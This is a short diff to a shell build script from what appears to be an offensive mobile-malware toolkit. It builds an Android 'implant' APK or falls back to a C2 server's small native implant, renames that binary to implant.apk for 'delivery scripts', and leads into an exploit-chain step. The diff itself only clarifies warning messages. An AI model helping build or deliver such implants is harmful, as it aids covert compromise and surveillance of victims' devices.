@@ -20,10 +20,16 @@ if command -v gradle &> /dev/null && [ -d "android_implant" ]; then
     cd ..
     echo "[+] Implant APK: implant.apk ($(wc -c < implant.apk) bytes)"
 else
-    echo "[!] Android SDK not found. Generating small native implant fallback..."
+    if [ ! -d "android_implant" ]; then
+        echo "[!] WARNING: 'android_implant' directory not found."
+    else
+        echo "[!] WARNING: Gradle not found in PATH."
+    fi
+    echo "[!] Generating small native implant fallback instead of a full APK..."
     python3 c2_server.py --generate-small-implant
     mv implant.bin implant.apk  # Use .apk name for compatibility with delivery scripts
-    echo "[+] Small implant fallback: implant.apk"
+    echo "[+] Small native implant fallback generated as: implant.apk"
+    echo "[!] NOTE: This 'implant.apk' is actually a native binary, not a real Android APK."
 fi
 
 # Generate exploit chain
